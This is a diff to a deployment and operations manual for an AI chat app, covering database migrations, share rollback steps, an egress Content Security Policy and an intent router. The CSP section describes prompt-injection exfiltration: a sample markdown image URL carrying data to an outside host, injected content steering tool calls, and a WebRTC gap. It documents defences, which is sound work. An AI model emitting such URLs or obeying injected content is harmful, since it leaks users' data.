@@ -399,9 +399,6 @@ AI_PRISM_TARGET=prod ./deploy.sh <PROFILE>
 **Manual, step by step** (the same sequence the script runs; use it to resume a failed run).
 Feature PRs do not commit `client/dist` or `server-dist`; release PRs rebuild and commit them.
 
-The release gate runs `databricks bundle plan -o json` with Databricks CLI ≥ 1.20 (the only engine there is the
-direct one), not only `bundle validate`: validate does not plan, so it passes configurations that fail on deploy.
-
 <!-- i18n: code-translated en=19a229b432d5 -->
 ```bash
 # validates the configuration (creates nothing)
@@ -490,6 +487,8 @@ server/migrations/NNNN_<name>.down.sql   its rollback (required)
 
 The `schema_migrations(version, name, checksum, applied_at)` table records what has been
 applied. Version `0001_baseline` is exactly the schema 1.4 created at boot.
+
+**The numbering has intentional gaps.** The versions `0004`, `0013`, `0022` and `0023` do not exist (they were reserved and never shipped), so `0001`..`0030` is **26 migrations**, not 30. A count of 26 rows in `schema_migrations` after a fresh install is correct, not a failure.
 
 **At boot (automatic).** The first request of each process runs `ensureSchema`, which
 applies the pending migrations in order. Each one runs in a transaction together with its
@@ -599,6 +598,39 @@ for a new feature go in `server/db/<feature>.js`, using `withTx` from `server/db
 seconds at current volume. If the ledger is large, deploy in a quiet window. Rollback is
 `node scripts/migrate.mjs down --to 0009`: it drops the policy and the index and touches no data.
 Only `server/db/adminUsage.ts` reads the ledger with the admin flag, and it returns aggregates.
+
+**`0030_live_sharing` (live sharing, server side).** It turns the dormant live policies of 0027 into a working feature. It adds `aip_sharing_max_rank()` (the admin's `sharing.maxRole`, read at every statement; a missing or invalid value reads as `manage`) and replaces three of 0027's functions (`aip_share_rank`, `aip_my_live_session_ids`, `aip_my_live_artifact_ids`) so every rank they compute is capped by it; adds two UPDATE policies named `aips_live_post_update` (on `chat_sessions` for a live rank of 2, and on `chat_messages` for a live rank of 2 on the rows the caller sent: every turn writes `variant_group`, `updated_at` and `chart_candidates` through them); and replaces `aipj_session_guard` with the column allowlist per rank (edit: `updated_at`, `chart_candidates`; manage adds `title`, `system_prompt`, `model`, `enabled_tools`; only the creator changes `user_email`, `project_id`, `ephemeral`, `embedding`) and a backstop that a chat with a valid live share cannot be moved into a project. Live stays **off** until an admin sets `sharing.live` to `on`. Its `down` drops the two policies by exact name, restores 0027's function bodies and guard, drops `aip_sharing_max_rank()`, and deletes no data; after it a live editor's turn no longer commits, so turn live off first (`sharing.live: off`). **Residual:** the per-chat turn lock (`server/turnLock.ts`) is in-process: with more than one app instance two people can start a turn on the same chat at once; both commit, in order, and nothing is lost.
+
+**`0029_share_owner_admin` (snapshot sharing UX).** The creator of a chat can now see and revoke a snapshot of it that a project manager made (`aips_source_owner_read`, `aips_source_owner_revoke`; she changes nothing else, and `aips_share_guard` now lets only the share's own creator change its expiry). The admin sharing card reads and revokes shares through two SECURITY DEFINER functions, `aip_admin_list_shares` (metadata only: no title, no token, no snapshot) and `aip_admin_revoke_share` (writes `revoked_at` only), both gated on the admin flag of the transaction (`app.is_admin`, set only behind the app's admin check); there is deliberately **no admin policy on `shares`**, because a policy cannot hide the snapshot column. `aipa_share_audit_insert` is replaced with one added branch: the chat's creator may audit her own `share.revoke` of a manager's snapshot, and no other `share.*` action for it (every other action keeps the 0027 predicate, so she cannot forge a `share.create` or `share.view` for someone else's share). DDL only, no data. Its `down` drops the two policies and the two functions by exact name and restores the guard and the audit policy to their 0027 bodies: after it the chat's creator no longer sees a manager's snapshot and the admin card has nothing to call. Rollback: `node scripts/migrate.mjs down --to 28`.
+
+**`0027_shares` (shares core and snapshot).** It creates `shares` and `share_recipients`, six `aip_*` functions, the `aips_*` policies, four triggers, and one INSERT policy on `admin_audit` (`aipa_share_audit_insert`), and replaces the body of `aipj_session_guard`. The artifact delete gate (`aips_session_owner_delete`, `aips_owner_delete_gate`) belongs to `0026_artifact_audit` and is not touched. Its `down` drops all of that (by the exact names it created), **deletes every share and every snapshot** (and with them every live grant, once live mode exists) and restores `aipj_session_guard` to its 0005 body; the `share.*` rows already in `admin_audit` stay. Recipients' own copies ("Fazer minha cópia") stay, because they are ordinary chats. Nothing else needs doing before it: `migrate.mjs down --to 26` reverts only it; 0026's policies and trigger stay.
+
+**`0026_artifact_audit` (Artifacts tab).** The owner of an artifact is the creator of its source chat, whoever authored it. It adds `aips_session_owner_delete` (a permissive DELETE policy on the four artifact tables, so the chat creator can delete another member's artifact) and `aips_owner_delete_gate` (its RESTRICTIVE twin: only the chat creator deletes, even with app-role SQL; the chat's own delete cascades regardless), an `AFTER DELETE` trigger (`aipa_artifact_deleted`, SECURITY DEFINER, pinned search_path) that writes the `artifact.delete` row of `admin_audit` for a delete that really happened, in the same transaction (target `artifact:<kind>:<id>`, no details), and the `aipa_artifact_audit_insert` policy that admits that row only from inside the trigger, so the app role cannot append one itself. The audit actor is always derived from `app.user_email` with the unkeyed hash; nothing the caller sets reaches it (the keyed `h2:` form of other audit rows is not used for this event). DDL only, no data, no lock beyond the policies and triggers. Rollback is `node scripts/migrate.mjs down --to <previous version>`: it drops the trigger, the function and the policies, the gate included (after that only the author can delete an artifact again) and keeps the `artifact.delete` rows already written (the table is append-only).
+
+**`0020_sharing_hardening` (project hardening, D84).** It keys `chat_genie_conversations` by (session, space, user), adds the
+seed columns and the Artifacts-tab indexes (plain `CREATE INDEX`: they build in seconds and briefly block writes to those four
+tables), and one INSERT policy on `admin_audit` (`aipa_project_audit_insert`) so a member can append the `project.*` rows of their
+own mutation. The old primary key `(session_id, space_id)` cannot hold the rows of several users for one space (the table has no
+primary key after 0020, only the expression unique index; do not add one), so the 0020 `down` refuses while such rows exist.
+
+The rollback target is 19 and it reverts **every** applied migration above 19, newest first, each in its own transaction: it does
+not stop at 0020. Today that is `0030_live_sharing`, `0029_share_owner_admin`, `0028_uc_skill_prefs` (it drops every user's UC skill modes and the record of which UC skill steered each answer), `0027_shares`, `0026_artifact_audit`, `0024_ds_owner_edits_global`, `0021_artifact_concurrency` and `0020_sharing_hardening`; in 2.0.0 it
+also includes any later one. `0019_model_removed` and everything below stay. The newer migrations are reverted **before** the runner
+reaches 0020, so if 0020 then refuses they are already gone: check the precondition first and start the rollback only when it holds.
+
+1. Check, read-only, as the identity that runs `migrate.mjs` (the 0020 `down` runs the same check):
+
+   ```sql
+   SELECT session_id, space_id, count(*) AS conversations
+     FROM ai_prism.chat_genie_conversations
+    GROUP BY session_id, space_id
+   HAVING count(*) > 1;
+   ```
+
+   No rows: go to step 3. Rows: do step 2 first.
+2. As the owner, off-hours: `node scripts/migrate.mjs dedupe-genie-conversations`. It keeps one row per (chat, space), the chat creator's first, then the most recently updated; it prints counts only and is idempotent (when unsure, run it again). It takes an `ACCESS EXCLUSIVE` lock on `chat_genie_conversations` and `chat_sessions` until it commits. The rows it removes are only Genie thread ids: the next turn of that user starts a new Genie conversation.
+3. `node scripts/migrate.mjs down --to 19 --yes`. The `project.*` rows already written to `admin_audit` stay (the table is append-only).
+4. Recovery, only if step 3 still stops at 0020 (a second user wrote a Genie conversation after the check): the migrations newer than 0020 are already reverted, and with `0024_ds_owner_edits_global` gone the design-system scope guard it installed is gone too. Do not leave the database like that: run `node scripts/migrate.mjs up`, which re-applies them (0020 is still applied), then repeat from step 1.
 
 ### 6.5 Tokens and Lakebase
 
@@ -1024,6 +1056,56 @@ credential"). Seen live; the grant fixed it.
 "ships off because the gateway does not forward" outcome nor the dedicated sandbox origin is needed. The feature still ships
 off by default, as designed. What this check did not cover: capturing a View in a real chat turn (it needs a service whose
 credential is per user or the caller's own Databricks identity) and the View running its bridge inside a real conversation.
+
+---
+
+### 6.17 Egress CSP (2.0.0): allow an origin, emergency switch, reading the logs
+
+From 2.0.0 the browser loads images, fonts, stylesheets, media, fetches and frames only from the app itself (plus `data:` and `blob:`). Text that a model or a tool writes into an answer, a document or a deck (`![x](https://host/p.png?d=<data>)`) can no longer make the browser call an outside host with no click. Versions before 2.0.0 do not have this protection: the answer to "are we exposed" is **upgrade to 2.0.0**.
+
+**Allow an origin (a design system that really uses a remote font or image).**
+- **Admin card, no redeploy:** Settings > Administrators > *External asset origins*. Add an `https://host[:port]` origin (no wildcard, path, IP address, or Databricks host), then save. The change reaches every replica within about 15 s and applies to pages loaded after that. Each change is recorded in the admin audit trail (`egress.settings`).
+- **`app.yaml`, for infrastructure as code:** `EXTERNAL_ASSET_ORIGINS` (space- or comma-separated origins). It is a floor: the card adds to it and cannot remove it. An invalid entry is dropped, never emitted.
+- An allowed origin opens **only** `img-src`, `font-src` and `style-src`. It never opens `connect-src`, `media-src`, `frame-src`, `default-src` or `script-src`. Anything an allowed origin receives in a URL is readable by whoever runs it, so add only hosts your organization controls, never shared hosting, form or script services. A design system that needs a script library must vendor it in the zip.
+
+**Emergency switch.** `CSP_EGRESS=report` in the `env` of `app.yaml`, then redeploy **the same build** (no rebuild; the bundle's `config.env` does not reach the app). The value must be exactly `report`: any other value (`Report`, `report `, a typo) keeps enforcement and writes one warning at boot. It removes only the browser part: the egress and script directives leave the enforced header, and the Report-Only policy keeps watching. It does **not** turn off the other layers, which stay on: the placeholder for external images in the chat and documents, the deck sanitizer (on save and on read), the `web_fetch` URL rule, and the system-prompt rule. Use it for a short time, fix the cause (usually an origin to allow), and remove it.
+
+**Reading the logs** (`databricks apps logs <app> -p <PROFILE>`; every line is one JSON object, see [§2](#2-logs)):
+
+```bash
+# a browser blocked a load (enforce) or would have (report): directive and origin only, never a path or a query
+grep -o '{"ts".*}' app.log | jq -r 'select(.msg | startswith("csp report:")) | .msg | sub("^csp report: "; "") | fromjson | [.disposition, .directive, .blocked, (.document // "")] | @tsv' | sort | uniq -c | sort -rn
+
+# the server removed or refused an external reference: surface, kind and host only
+grep -o '{"ts".*}' app.log | jq -r 'select(.msg | contains("egress_blocked")) | .msg | fromjson | [.surface, .kind, (.hosts | join(","))] | @tsv' | sort | uniq -c | sort -rn
+```
+
+- `csp_violation` (`csp report: {...}`): `directive` (`img-src`, `font-src`, `style-src`, `script-src`...), `blocked` (the origin, or `inline`, `eval`, `data`, `blob`; clipped to 120 characters, so a very long origin can be cut, without a marker), optional `document` (`about:srcdoc` for a frame), `disposition` (`enforce` or `report`). A rate limit per user (`CSP_REPORT_PER_MIN`, default 60) applies. A recurring `blocked` origin from a design system is the signal to allow it; a host you do not recognize that shows up right after a model turn is the attempt this release stops.
+- `egress_blocked`: `surface` (`answer`, `deck`, `document`, `web_fetch`), `kind` (`image`, `link`, `css`, `handler`, `url`), `hosts` (hostnames only), `count`, `route`, and `truncated` when a size cap was hit. A rate limit per user (`EGRESS_LOG_PER_MIN`, default 60; `0` = unlimited) applies. `request_id` and `user_hash` come from the request, so a line can be tied to the turn without carrying the content.
+
+**Tool arguments (what the browser rule cannot cover).** The CSP protects the browser. A tool runs on the server and can send what the model gives it:
+- Keep the serverless **network policy** of the workspace restrictive, so the Python tool (UC function) has no outbound network. The app cannot check this for you.
+- Review which **external MCP tools** can write or publish (post a message, create a ticket, send an email, upload a file), and disable the ones that are not needed (the MCP connections and the tool policy in Settings). Content the model read can ask it to call them.
+- **Web search** sends the query to the provider the admin chose ([web-search.md](web-search.md)). `web_fetch` only opens a URL that a user typed or that a `web_search`/`web_fetch` result listed; other tool results (Genie, MCP, files) do not count.
+
+**Known residual.** Inline script in a sandboxed frame (design-system cards, slides) can still open a WebRTC connection (a STUN packet reached a loopback listener in a Chromium probe). Navigating the frame to an outside host is blocked by `frame-src`. Closing WebRTC needs those frames on their own origin and policy (planned for 2.x).
+
+### 6.18 Intent router (2.0.0): `INTENT_ROUTER` and the OpenJev endpoint
+
+The turn decides what it is about (deck, document, spreadsheet, image, company data) with a Haiku classifier on turns the regexes cannot read ([web-search.md](web-search.md) and the tool policy are not affected). The router can also ask OpenJev (Qwen3.5 4B on System One), a small decision model that answers yes/no questions in one batched request (about 0.3 s, about US$ 0.04 per 1,000 turns).
+
+| Variable | Values | Effect |
+|---|---|---|
+| `INTENT_ROUTER` | `race` (default), `shadow`, `haiku` | `race`: both start together; when OpenJev is confident its rules decide and the Haiku request is aborted, otherwise Haiku decides; if both fail the regexes decide. `shadow`: Haiku still decides; OpenJev runs in parallel, is never awaited, and only writes the `intent_router` telemetry event. `haiku`: the Haiku classifier alone, as before (the revert). Any other value is `haiku`. |
+| `INTENT_OPENJEV_ENDPOINT` | default `system.ai.openjev-qwen35-4b` | The System One model used by `shadow` and `race`. An empty value turns OpenJev off. If the workspace does not have the endpoint (HTTP 404), the router logs one `intent router: OpenJev endpoint not found` line, uses Haiku, and tries again after 10 minutes. |
+
+`race` is the default, so a fresh install works with no setting (offline re-score on 40 held-out items: race 40/40, equal to Haiku, deck recall on multi-route requests 7/7). To revert, set `INTENT_ROUTER=haiku` in the `env` of `app.yaml` (the commented line is there) and redeploy the same build; there is no migration, and that is the whole rollback.
+
+- **Failures are logged:** an OpenJev HTTP error, timeout, network error or unreadable reply writes one `intent router: OpenJev <kind>; the Haiku classifier decides this turn` warning per kind every 10 minutes (never the message), and the turn goes on with Haiku.
+- **What it never does:** remove an enabled tool or web search. The OpenJev verdict on tools and web is a hint written to telemetry, nothing else.
+- **Ledger:** each OpenJev call is one `intent_openjev` row (input US$ 0.042 per 1M tokens, output 0). The model is not a chat model and never appears in the picker. The call does not carry `usage_context`, so it is not in the cost dashboard's per-app scope.
+- **Telemetry:** one `intent_router` span per classified turn with `mode`, `gate`, `regex`, `haiku`, `openjev_probs`, `resolved`, `confident`, `chosen_source` (`openjev`, `haiku` or `regex`), `ms_openjev`, `ms_haiku`, `haiku_empty`. It carries probabilities and decisions only, never the message text.
+- **Before `race` is the default:** compare `resolved` with `haiku` in shadow (agreement on the artifact policies, share of `confident` turns, p95 of `ms_openjev`).
 
 ---
 
